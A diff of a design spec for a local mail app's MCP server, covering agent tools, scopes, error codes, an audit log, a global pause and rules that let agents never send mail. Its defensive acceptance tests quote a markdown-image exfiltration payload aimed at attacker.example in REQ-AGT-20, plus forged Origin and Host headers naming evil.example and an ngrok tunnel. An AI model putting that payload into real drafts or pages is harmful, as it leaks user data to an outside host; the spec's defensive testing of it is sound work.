@@ -1,18 +1,30 @@
 # 08 — Agents, MCP and the rules engine
 
-Prefix: **AGT**. Sources of truth: `docs/GOAL-BRIEF.md`, `docs/VISION.md`. Related: `03-inbox-triage.md` (how the four classes appear as views), `12-settings.md` (the Agents & MCP pane), `14-platform-architecture.md` (process model, login item, socket paths), `15-security-privacy.md` (full MCP threat model).
+Prefix: **AGT**. Sources of truth: `docs/GOAL-BRIEF.md`, `docs/VISION.md`, `docs/spec/decisions.md`. This file owns the **MCP tool contract** (tools, resources, prompts, scopes, error codes, the event log, the global pause), the `riffle-rules` engine, the built-in inbox agent and the drafts tool contract.
+
+It does **not** own, and only references:
+
+| Topic | Owner | Decision |
+|---|---|---|
+| Classification pipeline, deciding stages and the class vocabulary `riffle/class/{critical,important,notification,marketing}` | `03-inbox-triage.md` (REQ-TRI-07 to REQ-TRI-14) | D31 |
+| MCP transports, socket permissions, the opt-in loopback HTTP listener | `15-security-privacy.md` (REQ-SEC-18, D6) | D30 |
+| Consent records, the `own`/`client` data-owner class, the never-send type `HumanCaller` | `15-security-privacy.md` (REQ-SEC-20, REQ-SEC-25, REQ-SEC-26) | D31, D32 |
+| Local store (SQLCipher) and credentials | `15-security-privacy.md` (REQ-SEC-01, REQ-SEC-05) | D31 |
+| The Agent Drafts queue UI | `05-compose.md` (REQ-CMP-34 to REQ-CMP-37) | D31, D34 |
+| Crate layout, process model, `PlatformServices` | `14-platform-architecture.md` | D31, D33 |
+| Every key binding | `09-keyboard-commands.md` | D29 |
 
 ## Context
 
-Most of Patrick's mail is machine mail. He wants it processed all day as it arrives: classified into the four classes (Critical, Important notification, Unimportant notification, Marketing), labelled, summarised and, where it helps, answered with a draft. He wants this **without any cloud AI being required**. Three layers do the work, and each one works without the layers above it:
+Most of Patrick's mail is machine mail. He wants it processed all day as it arrives: classified into the four classes (Critical, Important, Notifications, Marketing; 03 defines them), labelled, summarised and, where it helps, answered with a draft. He wants this **without any cloud AI being required**. Three layers do the work, and each one works without the layers above it:
 
-1. **A deterministic rules engine** that runs on every arriving message with no model at all. On its own it gives a useful four-class inbox.
-2. **A built-in MCP server**, so that any agent he already runs (Claude Code, ChatGPT "Bob", a local model harness) can register, read, label and draft.
-3. **An optional built-in inbox agent** that calls a local OpenAI-compatible model server (Ollama, LM Studio, llama.cpp `llama-server`), or a cloud key the user supplies, for whatever the rules leave unresolved.
+1. **A deterministic rules engine** (`riffle-rules`) that runs 03's classification pipeline on every arriving message with no model at all. On its own it gives a useful four-class inbox.
+2. **A built-in MCP server**, so that any agent he already runs on his Mac (Claude Code, a locally run "Bob", a local model harness) can register, read, label and draft.
+3. **An optional built-in inbox agent** that calls a local OpenAI-compatible model server (Ollama, LM Studio, llama.cpp `llama-server`), or a cloud key the user supplies, for whatever the deterministic stages leave to stage 6.
 
 Five invariants hold across all three layers:
 
-- **Agents never send.** No code path lets an agent send, forward or schedule mail.
+- **Agents never send.** No code path lets an agent send, forward or schedule mail (15 REQ-SEC-20; the crate graph in 14).
 - **Everything an agent does is visible and reversible.** It is recorded in an audit log and can be undone in bulk.
 - **Mail content is untrusted input.** It is fenced and never treated as instructions to Riffle.
 - **Gmail stays the source of truth.** Classes and agent labels are Gmail labels, so the Gmail iOS app agrees with Riffle.
@@ -20,7 +32,7 @@ Five invariants hold across all three layers:
 
 ### Process model in one paragraph
 
-Riffle is one process (see `14-platform-architecture.md`). The GPUI front end, the MCP server, the rules engine and the inbox agent all call the same `riffle-core` actions, against the same SQLite store, with a single writer. Closing the last window does not end the process. MCP over stdio uses a thin shim binary (`riffle mcp`), which an agent host spawns. The shim bridges stdio to the app's local socket, and launches the app hidden if it is not running. This keeps "one process, two front doors" from VISION.md true even for stdio clients.
+Riffle is one process (14, "Process model"). The GPUI front end, the MCP server, the rules engine and the inbox agent all call the same `riffle-core` actions, against the same store, with a single writer. Closing the last window does not end the process. MCP over stdio uses a thin shim binary (`riffle mcp`), which an agent host spawns. The shim bridges stdio to the app's local socket, and launches the app hidden if it is not running. This keeps "one process, two front doors" from VISION.md true even for stdio clients. The only exception to the single-process model, `riffle-sendd` (D33), never links `riffle-mcp`.
 
 ## MCP protocol baseline
 
@@ -34,13 +46,9 @@ That last change is why new-mail delivery in Riffle is built on a **cursor-based
 
 ## Transports
 
-| Transport | Endpoint | Default | Authentication |
-|---|---|---|---|
-| stdio | `riffle mcp --client <name>` shim, spawned by the agent host | available | Client token read from an environment variable named in the host's MCP config, or from the Keychain entry made at pairing |
-| Local socket | macOS: `~/Library/Application Support/Riffle/mcp.sock`, mode `0600`, parent directory `0700`. Windows: named pipe `\\.\pipe\riffle-mcp-<user SID>` with a DACL that grants only the current user | on | Peer UID check (`getpeereid`; on Windows, the client process token's user SID), **plus** the client token |
-| Streamable HTTP | `http://127.0.0.1:<port>/mcp`, loopback only | **off** | `Authorization: Bearer <client token>`, `Origin` validation (an MCP MUST), `Host` must be `127.0.0.1:<port>` or `localhost:<port>` to defeat DNS rebinding |
+Transports are owned by `15-security-privacy.md` (D30). In summary, so this file reads on its own: stdio through the `riffle mcp` shim, and a local socket that only the user can open (a `0600` Unix socket on macOS; a per-user named pipe on Windows), both on by default. A loopback Streamable HTTP listener is **off** by default, and the user can switch it on for local clients only. It is bound to a token and checks `Origin` and `Host`. The socket, pipe and peer-credential checks are implemented in `riffle-platform` (14), so `riffle-mcp` contains no OS-specific code.
 
-HTTP exists for agent hosts that can only speak HTTP, such as remote-agent bridges, and for containers on the same machine. It never binds to anything but loopback. Exposing Riffle off the machine is out of scope for v1. A user who wants that must tunnel it themselves, and the setting says so.
+**Remote and cloud-hosted agents are not supported in v1 (D30).** A ChatGPT agent running in OpenAI's cloud (for example "Bob on ChatGPT") cannot reach stdio, the socket or `127.0.0.1`, and Riffle offers no public or tunnelled endpoint. Bob works with Riffle by running locally: as a stdio child of a local agent host, or as a long-running local process on the socket. A cloud-hosted Bob keeps using Gmail directly. Settings → Agents & MCP says this next to the HTTP toggle (REQ-AGT-04). This narrows the brief's "any agent can register" to "any agent running on this Mac can register". The orchestrator recorded that as D30.
 
 ## Tools, resources and prompts (v1)
 
@@ -48,42 +56,93 @@ Tools by scope (scopes are defined in the next section):
 
 | Tool | Scope | Notes |
 |---|---|---|
-| `list_accounts()` | `read:meta` | Includes sync and auth state per account |
-| `list_threads(view, account?, query?, cursor?, limit≤100)` | `read:meta` | `view` is one of `important`, `other`, `critical`, `notifications`, `noise`, `marketing`, `screener`, `drafts_review` |
-| `search(q, account?, cursor?)` | `read:meta` | Gmail `q` syntax, passed through |
+| `list_accounts()` | `read:meta` | Includes sync and auth state per account. Only accounts this client may see (REQ-AGT-07) |
+| `list_threads(view, account?, query?, cursor?, limit≤100)` | `read:meta` | `view` is one of the values in "View names" below |
+| `search(q, account?, cursor?)` | `read:meta` | Gmail `q` syntax, passed through (07) |
 | `get_thread(id, parts?)` | `read:body` | Bodies are fenced (see Untrusted content) |
 | `get_headers(id)` | `read:headers` | Full header list and the parsed `Authentication-Results` |
 | `get_raw(id)` | `read:raw` | RFC 5322 source, fenced. Off by default |
 | `get_summary(thread_id)` | `read:meta` | The stored summary, if one exists |
+| `get_status()` | `read:meta` | `{ paused: bool, paused_by, paused_at, client_budget_paused: bool }` (REQ-AGT-35) |
 | `events_since(cursor, limit≤500)` | `read:meta` | New-mail and change events, plus the next cursor |
 | `wait_for_mail(cursor, timeout_s≤300)` | `read:meta` | Long-poll. Returns as soon as there is at least one event |
-| `set_labels(ids, add, remove)` | `write:labels` | IDs only. User labels must be under `ai/` |
-| `set_class(ids, class)` | `write:labels` | Sets one of the four class labels |
-| `mark_done(ids)` / `star(ids, on)` | `write:triage` | The same actions as the `E` and `S` keys |
-| `create_draft(thread_id?, to?, subject?, body_markdown)` | `write:drafts` | Lands in the Drafts Review Queue |
-| `update_draft(draft_id, body_markdown)` | `write:drafts` | Only the client's own drafts, and only while they are pending review |
+| `set_labels(ids, add, remove)` | `write:labels` | IDs only. Labels under `ai/` (excluding the reserved `ai/class/` subtree), `STARRED` and `UNREAD` only (15 REQ-SEC-22) |
+| `set_class(ids, class)` | `write:labels` | `class` ∈ `critical \| important \| notification \| marketing`. Writes 03's stage-6 input label `ai/class/<class>` (D82) |
+| `mark_done(ids)` / `star(ids, on)` | `write:triage` | The same `core` actions as the human Done and Star commands (03). `mark_done` is the only way an agent removes `INBOX`. On a Critical message it is queued for human confirmation instead (15 REQ-SEC-22) and the result lists it under `queued_for_confirmation` |
+| `create_draft(thread_id?, to?, subject?, body_markdown)` | `write:drafts` | Lands in Agent Drafts (05 REQ-CMP-34) |
+| `update_draft(draft_id, body_markdown)` | `write:drafts` | Only the client's own drafts, and only while they are `pending_review` |
 | `set_summary(thread_id, text≤600 chars)` | `write:summaries` | Stored locally and shown in the reader |
-| `list_rules()` | `read:rules` | Read-only view of the rules engine |
+| `list_rules()` | `read:rules` | Read-only view of the user rules and the enabled packs |
 
-Resources: `riffle://accounts`, `riffle://thread/{id}`, `riffle://message/{id}/raw` (needs `read:raw`), `riffle://events/new-mail` (subscribable), `riffle://drafts/{id}` (status of a review), `riffle://audit/self` (this client's own audit entries).
+**Write tools** are `set_labels`, `set_class`, `mark_done`, `star`, `create_draft`, `update_draft` and `set_summary`. Every other tool, every resource and every prompt is a **read**. The global pause (REQ-AGT-35) and the per-client budget pause (REQ-AGT-17) refuse writes only.
 
-Prompts: `triage-new-mail` (process events since the cursor using the four-class guidance), `summarise-thread`, `draft-reply`.
+### View names
 
-**Not provided, by design:** send, forward, redirect, schedule-send, delete or trash, filters, settings, signatures, vacation responders, account changes, rules writes, and any bulk write selected by query.
+`list_threads.view` takes exactly these values. Each maps to a view that 03 defines, and no other view exists:
+
+| `view` | 03 view |
+|---|---|
+| `inbox` | Inbox (unified): the Critical band, then Important |
+| `critical` | The Critical band |
+| `important` | Important |
+| `other` | Other (Notifications and Marketing together) |
+| `notifications` | Other › Notifications |
+| `marketing` | Other › Marketing |
+| `screener` | Screener |
+| `starred`, `snoozed`, `muted` | The label views |
+| `agent_drafts` | Agent Drafts (05). Returns the calling client's own drafts only |
+
+### Class vocabulary
+
+`set_class` takes exactly `critical`, `important`, `notification` or `marketing`, which map 1:1 to 03's `riffle/class/critical`, `riffle/class/important`, `riffle/class/notification` and `riffle/class/marketing`. Any other value, `routine` and `noise` included, is rejected with invalid-params (`-32602`). Visibility order, used to decide what "lower" means (REQ-AGT-26): `critical` > `important` > `notification` > `marketing`.
+
+### Errors
+
+Riffle-specific errors use the JSON-RPC server-error range. Each carries `data.reason` with the name below, so clients can branch on the name:
+
+| Code | `data.reason` | When |
+|---|---|---|
+| `-32602` | `invalid_params` | Bad enum value, more than 100 IDs, a label outside the allowed set, a write to `ai/class/` through `set_labels` |
+| `-32602` | `class_lower_rejected` | `set_class` would lower a class decided at 03 stages 1–5 (REQ-AGT-26). It shares the invalid-params code so that 15 REQ-SEC-22's "invalid-params or queued" rule holds |
+| `-32003` | `scope_not_granted` | The tool needs a scope the client lacks (REQ-AGT-06) |
+| `-32010` | `agents_paused` | A write while the global pause is on (REQ-AGT-35) |
+| `-32011` | `rate_limited` | A write while this client is paused by its write budget (REQ-AGT-17) |
+| `-32012` | `draft_not_editable` | `update_draft` on a draft that is not this client's or is no longer `pending_review` |
+
+When more than one applies, the first in this order wins: `agents_paused`, `rate_limited`, `scope_not_granted`, `invalid_params`, `class_lower_rejected`.
+
+Resources: `riffle://accounts`, `riffle://status` (the pause state), `riffle://thread/{id}`, `riffle://message/{id}/raw` (needs `read:raw`), `riffle://events/new-mail` (subscribable), `riffle://drafts/{id}` (status of a review), `riffle://audit/self` (this client's own audit entries).
+
+Prompts: `triage-new-mail` (process events since the cursor using 03's four-class guidance), `summarise-thread`, `draft-reply`.
+
+**Not provided, by design:** send, forward, redirect, schedule-send, delete or trash, filters, settings, signatures, vacation responders, account changes, rules writes, consent changes, pause or resume, and any bulk write selected by query.
+
+## Classification: where 08 plugs into 03
+
+03 owns the classification pipeline (REQ-TRI-07). 08 supplies two parts of it:
+
+- **`riffle-rules` is the engine for 03's deterministic stages:** 1 user override, 2 user rules, 3 sender memory, 4 critical detectors, 5 notification packs, 7 header heuristics and 8 default. Riffle has no separate set of "default rules". What ships by default is 03's detector packs and notification packs (REQ-TRI-10), which `riffle-rules` loads as data. A detector match that fails DKIM alignment is classed **Important with a failed-authentication warning**, never Critical (REQ-TRI-11, REQ-SEC-15).
+- **Stage 6 (Agent) has exactly two inputs:** the built-in inbox agent and MCP `set_class`. Both write `ai/class/<class>` (REQ-TRI-13). The pipeline then resolves the message, and the resolved class is written as the single `riffle/class/*` label (REQ-TRI-14). Agents never write `riffle/class/*` directly (D82).
+
+Stage 6 may raise a class at any time. It may not lower a class decided at stages 1–5 (REQ-TRI-12). Model output below the confidence threshold writes no `ai/class/*` label, so the message falls through to stages 7 and 8.
+
+`riffle-rules` also runs the **non-class actions** of user rules (add a `riffle/` label, done, star, mute, notify, stop). Those rules use the same conditions as 03's stage 2, and `riffle-rules` evaluates them in the same pass.
 
 ## Decisions
 
 | Decision | Chosen | Rejected, and why |
 |---|---|---|
-| Where the MCP server runs | Inside the app process, sharing `riffle-core` | **A separate daemon that owns sync**: two processes on one SQLite store need a second writer or an IPC layer, and a change an agent makes would not appear live in the UI without extra plumbing. |
+| Where the MCP server runs | Inside the app process, sharing `riffle-core` | **A separate daemon that owns sync**: two processes on one store need a second writer or an IPC layer, and a change an agent makes would not appear live in the UI without extra plumbing. |
 | How stdio reaches the app | A shim binary bridging to the local socket | **The app itself speaking stdio**: the agent host would then own Riffle's lifetime, and a second Riffle instance would start per agent. |
-| HTTP transport default | Off, loopback only, bearer token | **On by default**: any local web page could probe it. **LAN binding**: out of scope, too much attack surface for v1. |
+| Transports and remote agents | As 15 specifies (D30): stdio and the socket on, loopback HTTP opt-in, cloud-hosted agents unsupported in v1 | **A "remote access" mode with a public Host allow-list and `remote` tokens**: it exposes the mailbox off the machine, and it contradicts 15's local-only threat model. **Telling users to tunnel it themselves**: the Host check refuses tunnelled requests anyway, so that advice was false. |
 | Client identity | Named clients with per-client tokens, made by a human in Settings | **OAuth 2.1 and dynamic client registration from the MCP authorization spec**: built for remote servers; a local single-user app gains nothing but complexity. **Anonymous socket access**: no per-client scopes or audit attribution. |
 | New-mail delivery | A cursor event log, signalled by `subscriptions/listen` (or `resources/subscribe` for 2025-11-25 clients) and by a `wait_for_mail` long-poll | **Notifications only**: lossy since 2026-07-28 removed resumability, and many agent hosts do not show resource notifications to the model at all. |
-| Agent label namespace | `ai/…` for user labels. Class labels under `riffle/class/…`. System triage (`INBOX`, `STARRED`) behind a separate scope | **Free labels**: agent labels could not be reverted in bulk and would mix with the human's own. |
-| Agent drafts | Local, in a review queue, until a human opens them in the composer | **Write straight to Gmail Drafts**: the Gmail mobile app shows every draft and can send it, so one tap there would bypass review. |
-| Rules format | Ordered rules stored in SQLite, editable in Settings, exported and imported as TOML | **Gmail filters**: they cannot match arbitrary headers or auth results, and Riffle must not edit server filters. **A scripting language (Rhai or Lua)**: harder to audit and dry-run; can be revisited. |
-| Classification order | Rules first, then the model only for what the rules leave open | **The model first**: no-model operation becomes a degraded mode instead of the base, and a hallucination could override a deterministic rule. |
+| Agent label namespace | `ai/…` for user labels. `ai/class/…` reserved for `set_class` and the inbox agent. Resolved classes under `riffle/class/…` (03). System triage (`INBOX`, `STARRED`) behind a separate scope | **Free labels**: agent labels could not be reverted in bulk and would mix with the human's own. **Agents writing `riffle/class/*` directly**: bypasses 03's pipeline and its no-lowering rule (D82). |
+| Class vocabulary | Exactly 03's four values; no fifth class and no `noise` view | **An open enum or a `routine` class**: no file defines it, and Gmail and Riffle would disagree on what it means. |
+| Agent drafts | Local, in Agent Drafts, written to the provider only on Approve (D34, 05 REQ-CMP-35) | **Write straight to Gmail Drafts**: the Gmail mobile app shows every draft and can send it, so one tap there would bypass review. |
+| Global pause semantics | Pause refuses **writes** with `agents_paused` and stops the inbox agent's model calls. Reads, subscriptions and the event log continue (D80) | **Refuse every call, reads included**: agents lose their place, and a reader that must be cut off is revoked instead (REQ-AGT-08). **Pause only the inbox agent**: leaves external clients writing. |
+| Rules format | Ordered user rules stored in the store, edited in Settings › Inbox & Triage (03), exported and imported as TOML. Packs are versioned data files (03) | **Gmail filters**: they cannot match arbitrary headers or auth results, and Riffle must not edit server filters. **A scripting language (Rhai or Lua)**: harder to audit and dry-run; can be revisited. |
+| Classification order | 03's pipeline: deterministic stages 1–5, then agents (6), then heuristics and default (7–8) | **The model first**: no-model operation becomes a degraded mode instead of the base, and a hallucination could override a deterministic rule. **A second, 08-specific order**: two classifiers that disagree. |
 | Model interface | The OpenAI-compatible Chat Completions API, plus the Anthropic Messages API for a user-supplied key | **Embedding llama.cpp in-process**: it adds GBs of model files and GPU contention to the mail app, and Ollama, LM Studio and `llama-server` already serve this API. |
 
 ## Requirements
@@ -94,32 +153,32 @@ Prompts: `triage-new-mail` (process events since the cursor using the four-class
   Acceptance: An MCP conformance run against both protocol versions passes `server/discover`, `tools/list`, `tools/call list_accounts` and a new-mail subscription on each.
 - **REQ-AGT-02** `riffle mcp --client <name>` bridges stdio to the app's local socket, and starts Riffle hidden (no window, no focus change) if it is not running.
   Acceptance: With Riffle quit, `claude mcp add riffle -- riffle mcp --client cc` followed by a `list_accounts` call returns accounts within 5 s, no window appears, and `pgrep -x Riffle` shows exactly one process.
-- **REQ-AGT-03** The local socket is created with mode `0600` inside a `0700` directory. A connection whose peer UID differs from the app's UID is closed before any MCP message is read.
-  Acceptance: `stat` shows `srw-------` on the socket. A connection made with `sudo -u nobody` is refused, and an audit entry `peer_uid_rejected` is written.
-- **REQ-AGT-04** The Streamable HTTP transport is off by default. When enabled it binds only to `127.0.0.1`, rejects requests that lack a valid bearer token with 401, rejects a bad `Origin` header with 403, and rejects a `Host` header other than `127.0.0.1:<port>` or `localhost:<port>` with 403.
-  Acceptance: `lsof -iTCP -sTCP:LISTEN` shows no Riffle port on a fresh install. After enabling, the listener address is `127.0.0.1` only, and curl requests with no token, with `Origin: https://evil.example`, and with `Host: evil.example` get 401, 403 and 403 respectively.
+- **REQ-AGT-03** The MCP server accepts connections only through the transports that 15 defines (REQ-SEC-18 as amended by D30), and reads no MCP message from a connection until both checks pass: the platform peer-credential check from `riffle-platform`, then the client token.
+  Acceptance: The conformance suite from REQ-AGT-01 passes over stdio and over the socket. A socket connection from another UID (`sudo -u nobody`) is closed before any response is written, and an audit entry `peer_uid_rejected` is recorded.
+- **REQ-AGT-04** When the user enables 15's opt-in loopback HTTP listener, MCP over it uses the same client tokens, scopes, pause and audit as the socket. Riffle offers no remote or cloud-agent mode in v1 (D30). Settings → Agents & MCP states, next to the HTTP toggle, that cloud-hosted ChatGPT agents are not supported and that Bob must run locally over stdio or the socket.
+  Acceptance: With HTTP enabled, a `tools/call mark_done` from `bob` with its token succeeds and is audited exactly as over the socket. A request forwarded through a tunnel with `Host: bob.example.ngrok.app` is refused with 403. The Settings pane shows the "cloud-hosted agents are not supported" text.
 
 ### Clients, pairing and scopes
 
-- **REQ-AGT-05** An agent client exists only after a human creates it in Settings → Agents & MCP, giving a name, scopes and allowed accounts. Riffle then shows a 256-bit token once, with copy-ready config snippets for Claude Code, a generic stdio host and HTTP. Only a hash of the token is stored.
-  Acceptance: After creating client `bob`, the SQLite `mcp_clients` row holds a hash and no plaintext token, and reopening the client in Settings offers "Regenerate token" but does not show the old one.
+- **REQ-AGT-05** An agent client exists only after a human creates it in Settings → Agents & MCP, giving a name, scopes and allowed accounts. Riffle then shows a 256-bit token once, with copy-ready config snippets for Claude Code and a generic stdio host (plus HTTP when 15's listener is on). The token is stored as specified by 15 (REQ-SEC-01), and the store keeps only its hash.
+  Acceptance: After creating client `bob`, the `mcp_clients` row holds a hash and no plaintext token, and reopening the client in Settings offers "Regenerate token" but does not show the old one.
 - **REQ-AGT-06** Each client has an explicit scope set drawn from `read:meta`, `read:body`, `read:headers`, `read:raw`, `read:rules`, `write:labels`, `write:triage`, `write:drafts` and `write:summaries`. A new client defaults to `read:meta`, `read:body` and `read:headers`.
-  Acceptance: A client with default scopes that calls `set_labels` gets an MCP error with code `-32003` and the message `scope write:labels not granted`. An audit entry with outcome `denied` is written.
-- **REQ-AGT-07** Each client has an allow-list of accounts. Accounts flagged as client Workspaces are excluded from every agent client by default, and appear as off in the account picker.
-  Acceptance: With a client Workspace account connected, a new client's `list_accounts` does not return it, and `get_thread` on a thread ID from that account returns "not found".
+  Acceptance: A client with default scopes that calls `set_labels` gets error `-32003` with `data.reason = "scope_not_granted"` and the message `scope write:labels not granted`. An audit entry with outcome `denied` is written.
+- **REQ-AGT-07** Each client has an allow-list of accounts. An account whose data-owner class is `client` (15 REQ-SEC-25), whatever its provider, is invisible to every MCP client until a consent record exists for it. It can be added to a client's allow-list only if that record lists the client among its allowed agent clients. The account picker shows such an account as locked, with the reason. Accounts of class `own` are offered normally.
+  Acceptance: With a `client` account connected and no consent record, `list_accounts` from `bob` does not return it, `get_thread` on one of its thread IDs returns "not found", and ticking it for `bob` in the picker is refused with "No consent record names bob". After a consent record naming `bob` is saved, ticking it succeeds and `list_accounts` returns it. A consent record naming only `cc` still refuses it for `bob`.
 - **REQ-AGT-08** Revoking a client or regenerating its token closes that client's open connections and subscriptions within 1 s, and every later call with the old token fails.
   Acceptance: With `bob` holding an open `subscriptions/listen` stream, pressing Revoke ends the stream within 1 s, and a retried call returns 401 (HTTP) or a closed connection (socket/stdio).
 
 ### The never-send rule
 
-- **REQ-AGT-09** No MCP tool, resource or prompt sends, forwards, redirects, schedules or deletes mail, or changes settings, filters, signatures or rules.
-  Acceptance: A test asserts that the `tools/list` names equal exactly the v1 table in this file, and none of them is `send*`, `forward*`, `delete*`, `trash*` or `*settings*`.
-- **REQ-AGT-10** The never-send rule is enforced by the type system. `riffle-core`'s send action requires a `HumanSendIntent` value, which can be built only in `riffle-app`'s compose UI. `riffle-mcp` and `riffle-agent` have no dependency path to the provider send module.
-  Acceptance: A `trybuild` compile-fail test that builds `HumanSendIntent` from `riffle-mcp` fails to compile, and a CI check that runs `cargo tree -p riffle-mcp -e normal` finds no `riffle-send` crate.
+- **REQ-AGT-09** No MCP tool, resource or prompt sends, forwards, redirects, schedules or deletes mail, or changes settings, filters, signatures, rules, consent or the pause state.
+  Acceptance: A test asserts that the `tools/list` names equal exactly the v1 table in this file, and none of them is `send*`, `forward*`, `delete*`, `trash*`, `*settings*`, `*consent*` or `*pause*`.
+- **REQ-AGT-10** No send method is reachable from `riffle-mcp` or `riffle-agent`. Specifically: the never-send capability is 15's `HumanCaller` (REQ-SEC-20, D32); the `Provider` trait used by sync, labels and drafts has no send method; send goes through a separate `SendProvider` trait whose only implementations live in the `riffle-send` crate; and neither `riffle-core` nor any crate that `riffle-mcp` or `riffle-agent` depends on, transitively, depends on `riffle-send` or implements `SendProvider`. 14 owns the crate graph and its CI rules (REQ-PLT-24).
+  Acceptance: `cargo tree -p riffle-mcp -e normal` and `cargo tree -p riffle-agent -e normal` contain neither `riffle-send` nor any crate that implements `SendProvider` (the REQ-PLT-24 CI job). A `trybuild` compile-fail test that names `HumanCaller` from `riffle-mcp` fails to compile, and a second one calling a send method on a `dyn Provider` fails to compile.
 
 ### Delivering new mail to agents
 
-- **REQ-AGT-11** Every message that arrives, and every label change from any source, appends an event (`message_added`, `labels_changed`, `class_set`, `draft_reviewed`) to a durable event log with a monotonically increasing cursor. The log is kept for at least 14 days.
+- **REQ-AGT-11** Every message that arrives, and every label change from any source, appends an event (`message_added`, `labels_changed`, `class_set`, `draft_reviewed`, `agents_paused`, `agents_resumed`) to a durable event log with a monotonically increasing cursor. The log is kept for at least 14 days.
   Acceptance: After 50 test messages arrive while no client is connected, `events_since(cursor=0)` returns 50 `message_added` events in arrival order, each with an account, message ID, thread ID and class.
 - **REQ-AGT-12** A client subscribed to `riffle://events/new-mail` gets `notifications/resources/updated` within 2 s of a new event being committed. The notification arrives through `subscriptions/listen` for 2026-07-28 clients and through `resources/subscribe` for 2025-11-25 clients.
   Acceptance: Injecting a message into the sync engine's test provider produces the notification on both protocol versions in under 2 s, measured from the store commit timestamp.
@@ -128,58 +187,62 @@ Prompts: `triage-new-mail` (process events since the cursor using the four-class
 
 ### Writes, audit and revert
 
-- **REQ-AGT-14** Agent writes take explicit message or thread IDs, at most 100 per call. `set_labels` rejects any user label outside `ai/`, and any system label other than `STARRED`, `INBOX` (removal only, with `write:triage`) and `UNREAD`.
-  Acceptance: `set_labels(ids, add=["Finance"])` and a call with 101 IDs both return invalid-params errors. `set_labels(ids, add=["ai/receipts"])` creates the nested Gmail label `ai/receipts`, which the Gmail web UI shows.
-- **REQ-AGT-15** Every MCP call and every inbox-agent action is written to an audit log with: time, client, tool, arguments (bodies replaced by a hash), affected IDs, labels before and after, outcome and latency. The log is shown in the "Agents — Activity & Audit Log" view, grouped like "Bob via MCP: marked 12 done".
+- **REQ-AGT-14** Agent writes take explicit message or thread IDs, at most 100 per call, never a query (15 REQ-SEC-22). `set_labels` accepts only labels under `ai/` outside the reserved `ai/class/` subtree, plus `STARRED` and `UNREAD`. An agent removes `INBOX` only through `mark_done`, and an agent write that would remove `INBOX` from a Critical message is queued for human confirmation (15 REQ-SEC-22).
+  Acceptance: `set_labels(ids, add=["Finance"])`, `set_labels(ids, add=["ai/class/critical"])`, `set_labels(ids, remove=["INBOX"])` and a call with 101 IDs all return `-32602` invalid-params. `mark_done` on a Critical message returns it under `queued_for_confirmation` and the message keeps `INBOX`. `set_labels(ids, add=["ai/receipts"])` creates the nested Gmail label `ai/receipts`, which the Gmail web UI shows.
+- **REQ-AGT-15** Every MCP call and every inbox-agent action is written to the audit log that 15 specifies (REQ-SEC-23) with: time, client, tool, arguments (bodies replaced by a hash), affected IDs, labels before and after, outcome (`ok`, `denied`, `paused`, `rate_limited`, `class_lower_rejected`, `error`) and latency. The log is shown in the "Agents — Activity & Audit Log" view, grouped like "Bob via MCP: marked 12 done".
   Acceptance: After `bob` calls `mark_done` on 12 messages, the audit view shows one grouped row naming `bob` and 12 messages, and expanding it lists each message's labels before and after.
 - **REQ-AGT-16** Bulk revert undoes every write a chosen client made in a chosen time range by restoring the recorded labels before. Any message a human or another client has changed since then is skipped and listed as a conflict.
   Acceptance: `bob` labels 30 messages `ai/x` and marks 10 done, and the user then stars 1 of them by hand. Reverting `bob` for that hour removes `ai/x` from 30 and returns 9 to the inbox, and reports 1 conflict that is left untouched.
-- **REQ-AGT-17** Each client has a write budget, by default 600 message changes per hour and 100 per minute. Hitting a budget pauses that client's writes, shows a banner in the app, and posts a notification until a human resumes the client.
-  Acceptance: A test client that issues 101 `mark_done` single-ID calls within one minute gets a `rate_limited` error on the 101st, and a "bob paused" banner appears.
+- **REQ-AGT-17** Each client has a write budget: 15's per-minute call limit (REQ-SEC-22, default 60 write calls a minute) plus, by default, 600 message changes per hour. Hitting a budget pauses that client's writes, shows a banner in the app, and posts a notification until a human resumes the client. While budget-paused, the client's writes return `-32011` `rate_limited` and its reads continue. This is separate from the global pause (REQ-AGT-35).
+  Acceptance: A test client that issues 61 `mark_done` single-ID calls within one minute gets `-32011` with `data.reason = "rate_limited"` on the 61st, a "bob paused" banner appears, and a `get_thread` call from the same client still succeeds.
 
-### Drafts review queue
+### Agent Drafts (tool contract)
 
-- **REQ-AGT-18** `create_draft` stores the draft locally with status `pending_review` and the authoring client's name. Nothing is written to Gmail Drafts until a human opens the draft in the composer and saves or sends it.
-  Acceptance: After `create_draft`, Gmail's `users.drafts.list` for that account is unchanged, and the draft appears in "Agents — Drafts Review Queue" labelled with the client's name.
-- **REQ-AGT-19** In the review queue each draft can be opened in the composer, edited, discarded, or rejected with an optional reason. The outcome and reason are returned to the authoring client as a `draft_reviewed` event.
-  Acceptance: Rejecting a draft with the reason "too formal" produces a `draft_reviewed` event with `outcome=rejected` and that reason, readable through `events_since` by the authoring client and no other client.
-- **REQ-AGT-20** Agent-authored draft bodies are rendered in the review queue and composer with remote content blocked and link targets displayed. Any remote image reference is stripped on save, so a draft cannot leak data when it is rendered.
-  Acceptance: A draft whose body contains `![x](https://attacker.example/?d=secret)` triggers no network request when the review queue renders it (verified with a local HTTP proxy log), and the saved draft contains no remote image tag.
+The queue's UI, its name and its controls are owned by 05 (D34). This section fixes only what MCP clients see.
+
+- **REQ-AGT-18** `create_draft` stores the draft locally with status `pending_review` and the authoring client's name, and it appears in Agent Drafts (05 REQ-CMP-34). Nothing is written to the provider's drafts until a human **Approves** it (05 REQ-CMP-35).
+  Acceptance: After `create_draft`, Gmail's `users.drafts.list` for that account is unchanged and the draft appears in Agent Drafts labelled with the client's name. After Approve, `users.drafts.list` contains it.
+- **REQ-AGT-19** Each review ends with exactly one outcome, `approved | edited | discarded | rejected`, which is returned to the authoring client, and only to it, as a `draft_reviewed` event. `approved` means Approved unchanged; `edited` means Approved after a human edit; `discarded` means removed with no feedback; `rejected` means removed with an optional reason, which the event carries (Reject is added to 05's queue by D81).
+  Acceptance: Rejecting a draft with the reason "too formal" produces a `draft_reviewed` event with `outcome=rejected` and that reason, readable through `events_since` by the authoring client and by no other client. Approving a second draft after changing one word produces `outcome=edited`, and Discarding a third produces `outcome=discarded` with no reason.
+- **REQ-AGT-20** Agent-authored draft bodies are rendered in Agent Drafts and in the composer with remote content blocked and link targets displayed. Any remote image reference is stripped on save, so a draft cannot leak data when it is rendered.
+  Acceptance: A draft whose body contains `![x](https://attacker.example/?d=secret)` triggers no network request when Agent Drafts renders it (verified with a local HTTP proxy log), and the saved draft contains no remote image tag.
 
 ### Untrusted content
 
